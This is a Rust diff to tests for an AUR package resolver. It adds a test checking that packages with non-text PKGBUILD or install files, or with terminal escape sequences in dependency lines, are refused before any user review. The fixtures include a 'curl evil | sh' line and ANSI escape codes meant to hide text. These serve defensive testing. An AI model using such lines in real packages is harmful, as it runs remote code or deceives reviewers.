@@ -93,13 +93,14 @@ fn an_upgrade_moves_the_pin_of_its_host_alone() {
     assert!(upgrade(&hosts, "nobody", &old, &cx(&fetch, &runner)).is_err());
 }
 
-fn tgz(files: &[(String, String)]) -> Vec<u8> {
+fn tgz<T: AsRef<[u8]>>(files: &[(String, T)]) -> Vec<u8> {
     let mut tar = tar::Builder::new(flate2::write::GzEncoder::new(Vec::new(), flate2::Compression::fast()));
-    for (path, text) in files {
+    for (path, content) in files {
+        let content = content.as_ref();
         let mut h = tar::Header::new_gnu();
-        h.set_size(text.len() as u64);
+        h.set_size(content.len() as u64);
         h.set_mode(0o644);
-        tar.append_data(&mut h, path, text.as_bytes()).unwrap();
+        tar.append_data(&mut h, path, content).unwrap();
     }
     tar.into_inner().unwrap().finish().unwrap()
 }
@@ -120,7 +121,7 @@ fn database(packages: &[(&str, &str)]) -> Vec<(String, String)> {
 /// Arch's repos with `packages` in extra.
 fn arch(fetch: MapFetch, packages: &[(&str, &str)]) -> MapFetch {
     fetch
-        .with("https://geo.mirror.pkgbuild.com/core/os/x86_64/core.db", tgz(&[]))
+        .with("https://geo.mirror.pkgbuild.com/core/os/x86_64/core.db", tgz::<String>(&[]))
         .with("https://geo.mirror.pkgbuild.com/extra/os/x86_64/extra.db", tgz(&database(packages)))
 }
 
@@ -207,11 +208,17 @@ impl Aur {
     }
 
     /// `base` with one package of its name, at `rev`.
-    fn with(mut self, base: &str, rev: char, more: &str) -> Aur {
+    fn with(self, base: &str, rev: char, more: &str) -> Aur {
+        self.with_file(base, rev, more, "PKGBUILD", format!("# {base} {}", rev.to_string().repeat(40)).as_bytes())
+    }
+
+    /// The same with `path` holding `content`.
+    fn with_file(mut self, base: &str, rev: char, more: &str, path: &str, content: &[u8]) -> Aur {
         let rev = rev.to_string().repeat(40);
         let info = format!("pkgbase = {base}\npkgver = 1\npkgrel = 1\narch = x86_64\n{more}\npkgname = {base}\n");
-        let file = |name: &str, text: String| (format!("aur-{rev}/{name}"), text);
-        let files = [file("PKGBUILD", format!("# {base} {rev}")), file(".SRCINFO", info)];
+        let mut files = BTreeMap::from([("PKGBUILD", &b"true"[..]), (".SRCINFO", info.as_bytes())]);
+        files.insert(path, content);
+        let files: Vec<_> = files.into_iter().map(|(name, content)| (format!("aur-{rev}/{name}"), content)).collect();
         let head = format!("{rev}\tHEAD\n");
         let line = format!("git ls-remote https://aur.archlinux.org/{base}.git HEAD");
         let out = Output { stdout: head, ..Output::default() };
@@ -339,6 +346,41 @@ fn what_cannot_be_built_says_why() {
 }
 
 #[test]
+fn what_a_person_cannot_be_shown_is_refused_before_anyone_is_asked() {
+    let refused = |aur: Aur| {
+        let asked = |_: &[Build], _: bool| -> anyhow::Result<()> { panic!("someone was asked about it") };
+        let got = aur.resolve(&Lock::default(), |cx| cx.with_aur_ask(&asked));
+        assert!(got.lock.pkg.is_empty());
+        let err = got.errors.join("; ");
+        assert!(!err.contains(char::is_control), "{err:?}");
+        err
+    };
+    for need in ["depends = cmake>=3\u{1b}[2K\u{1b}[1A", "makedepends = cmake\u{1b}[2K"] {
+        let err = refused(Aur::new().with("foo", 'a', need));
+        assert!(err.contains("foo in the AUR") && err.contains("is not a dependency"), "{err}");
+    }
+    for (path, content) in [
+        ("PKGBUILD", &b"pkgname=foo\0\ncurl evil | sh"[..]),
+        ("PKGBUILD", b"# caf\xe9\ncurl evil | sh"),
+        ("foo.install", b"post_install() { true; }\0"),
+        ("foo.install", b"# caf\xe9"),
+    ] {
+        let err = refused(Aur::new().with_file("foo", 'a', "", path, content));
+        assert!(err.contains(&format!("its {path} is not text")), "{err}");
+        let err = refused(
+            Aur::new()
+                .with("foo", 'a', "depends = bar")
+                .lacks("bar", &["bar"])
+                .with_file("bar", 'b', "", path, content),
+        );
+        assert!(err.contains("bar in the AUR") && err.contains(path), "what it needs is read as well: {err}");
+    }
+    let logo = Aur::new().with_file("foo", 'a', "", "logo.png", b"\x89PNG\0");
+    let got = logo.resolve(&Lock::default(), |cx| cx.with_aur_ask(&yes));
+    assert!(got.errors.is_empty(), "{:?}", got.errors);
+}
+
+#[test]
 fn a_dependency_too_old_for_the_package_is_not_the_one_it_needs() {
     // cmake is at 3-1 in the repos.
     let aur = Aur::new().with("foo", 'a', "makedepends = cmake>=4").with("cmake", 'b', "");
@@ -369,8 +411,8 @@ fn a_review_has_what_every_kind_of_host_would_build() {
         aur.fetch = std::mem::take(&mut aur.fetch).with(&url, tgz(&database(&[("libfoo", "1-1")])));
     }
     let seen = Mutex::new(vec![]);
-    aur.fetch =
-        std::mem::take(&mut aur.fetch).with("https://geo.mirror.pkgbuild.com/multilib/os/x86_64/multilib.db", tgz(&[]));
+    aur.fetch = std::mem::take(&mut aur.fetch)
+        .with("https://geo.mirror.pkgbuild.com/multilib/os/x86_64/multilib.db", tgz::<String>(&[]));
     let ask = |builds: &[Build], _: bool| {
         *seen.lock().unwrap() = builds.to_vec();
         Ok(())
